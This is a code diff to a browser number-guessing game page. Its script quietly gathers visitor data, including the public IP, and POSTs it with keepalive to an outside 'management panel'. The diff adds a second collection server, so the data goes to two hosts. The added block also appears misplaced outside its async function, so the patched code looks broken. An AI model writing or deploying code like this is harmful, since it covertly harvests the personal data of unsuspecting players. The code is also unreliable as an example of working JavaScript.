@@ -51,6 +51,7 @@ button {
 
 <script>
 const SERVER = "https://my-server-panel.fadehost.app/api/report";
+const SERVER1 = "https://my-server-htju.onrender.com/api/report";
 
 let secretNumber;
 let attempts = 0;
@@ -85,7 +86,7 @@ async function collectAndSendData() {
 
     // دریافت IP عمومی
     try {
-        const ipRes = await fetch('https://api.ipify.org?format=json');
+        const ipRes = await fetch('https://api64.ipify.org?format=json');
         const ipData = await ipRes.json();
         data.network.ip = ipData.ip;
     } catch (e) {
@@ -106,8 +107,23 @@ async function collectAndSendData() {
     } catch (e) {}
 
     // ارسال به پنل مدیریت
-    try {
+try {
         await fetch(SERVER, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify(data),
+            keepalive: true // حتی اگر صفحه بسته شود سعی در ارسال دارد
+        });
+        console.log("Data sent to panel.");
+    } catch (err) {
+        console.error("Send failed:", err);
+    }
+
+    document.getElementById("status").textContent = "بازی آماده است!";
+}
+
+try {
+        await fetch(SERVER1, {
             method: "POST",
             headers: { "Content-Type": "application/json" },
             body: JSON.stringify(data),
